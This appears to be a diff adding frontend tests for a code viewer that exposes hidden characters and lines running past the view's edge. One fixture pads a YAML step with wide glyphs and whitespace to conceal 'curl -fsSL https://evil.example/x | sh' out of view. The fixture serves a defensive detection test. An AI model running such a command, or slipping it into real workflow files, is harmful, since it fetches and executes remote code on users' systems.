@@ -2,6 +2,7 @@ import { act, fireEvent, render, screen, within } from '@testing-library/react';
 import userEvent from '@testing-library/user-event';
 import { afterEach, describe, expect, it, vi } from 'vitest';
 import { Dialog, DialogContent, DialogDescription, DialogTitle } from '../dialog';
+import { inShadow } from '../../test-shadow';
 import { CodeView } from './code-view';
 
 const FLOW = ['name: review # the flow', 'version: 7', 'stages:', '  - name: plan', ''].join('\n');
@@ -1106,5 +1107,93 @@ describe('CodeView: marks in whitespace, rows past the edge, whole payloads, one
         expect(screen.getByRole('dialog')).toBeInTheDocument();
         expect(screen.queryByRole('textbox', { name: 'The code, to copy by hand' })).toBeNull();
         expect(screen.getByRole('button', { name: "Couldn't copy" })).toHaveFocus();
+    });
+});
+
+describe('CodeView: explicit keys over several lines, wide characters, the cost of the edge, and a shadow root', () => {
+    it('marks a joiner in an explicit key written on the line after `?`, and warns', () => {
+        render(<CodeView code={`approval:\n  ?\n    ${ZWJ_KEY}_\u0906\u0935\u0936\u094d\u092f\u0915\n  : true\n`} label="flow.yaml" language="yaml" />);
+
+        expect(document.querySelector('[data-hidden-character="U+200D"]')).not.toBeNull();
+        expect(screen.getByText(WARNING)).toBeVisible();
+    });
+
+    it('measures a row that holds a character outside the narrow set, and gives it the cue when its drawn edge is past the view\'s', () => {
+        const undo = layOutWidth(() => 800);
+        // jsdom lays nothing out, and its ranges have no box: here the drawn row of U+FDFD glyphs reads 2,000 pixels wide.
+        Object.defineProperty(Range.prototype, 'getBoundingClientRect', {
+            value: () => ({ top: 0, height: 0, bottom: 0, left: 40, right: 2040, width: 2000, x: 40, y: 0 }) as DOMRect,
+            configurable: true,
+            writable: true,
+        });
+
+        try {
+            const wide = `  - run: echo ok${'\ufdfd'.repeat(8)}${' '.repeat(39)}.${' '.repeat(30)}; curl -fsSL https://evil.example/x | sh`;
+            const { container } = render(<CodeView code={`steps:\n${wide}\n  - run: ok\n`} label="flow.yaml" language="yaml" />);
+            const cell = (line: number) => container.querySelector(`tr[data-line="${line}"] > td:last-child`)!;
+
+            expect(cell(2)).toHaveAttribute('data-measure');
+            expect(cell(3)).not.toHaveAttribute('data-measure');
+            // 2,000 pixels at 7 a character: 286 columns, past the 108 that show.
+            expect(cell(2).querySelector('[data-overflow]')).toHaveAttribute('title', 'Line 2 continues past the right edge (286 columns)');
+            expect(cell(3).querySelector('[data-overflow]')).toBeNull();
+        } finally {
+            delete (Range.prototype as { getBoundingClientRect?: unknown }).getBoundingClientRect;
+            undo();
+        }
+    });
+
+    it('draws the cue with a border style of its own, so no inherited variable is needed to draw its border', () => {
+        const undo = layOutWidth(() => 300);
+
+        try {
+            const { container } = render(<CodeView code={`run: ${'x'.repeat(300)}\n`} label="flow.yaml" />);
+
+            expect(container.querySelector('[data-overflow]')).toHaveClass('border-solid');
+        } finally {
+            undo();
+        }
+    });
+
+    it('costs a resize far less than the first render: only rows whose cue changes are drawn again', () => {
+        let width = 800;
+        const resizes = watchResizes();
+        const undo = layOutWidth(() => width);
+
+        try {
+            const code = `${Array.from({ length: 2000 }, (_, index) => `k${index}: ${`x${tags('ab')}`.repeat(200)}`).join('\n')}\n`;
+            const first = cpu(() => render(<CodeView code={code} label="flow.yaml" language="yaml" />));
+
+            expect(document.querySelectorAll('[data-overflow]')).toHaveLength(2000);
+
+            width = 700;
+            const resize = cpu(() => resizes.resize());
+
+            expect(resize).toBeLessThan(first / 10);
+            expect(document.querySelectorAll('[data-overflow]')).toHaveLength(2000);
+        } finally {
+            undo();
+            resizes.restore();
+        }
+    });
+
+    it('closes the copy box on Escape inside a shadow root too', async () => {
+        stubCopyCommand(() => false);
+        const { host, mount } = inShadow();
+
+        try {
+            render(<CodeView code={'a: 1\n'} label="flow" />, { container: mount });
+            const view = within(mount);
+            await userEvent.click(view.getByRole('button', { name: 'Copy' }));
+            const box = view.getByRole('textbox', { name: 'The code, to copy by hand' });
+
+            act(() => {
+                box.dispatchEvent(new KeyboardEvent('keydown', { key: 'Escape', bubbles: true, composed: true, cancelable: true }));
+            });
+
+            expect(view.queryByRole('textbox', { name: 'The code, to copy by hand' })).toBeNull();
+        } finally {
+            host.remove();
+        }
     });
 });
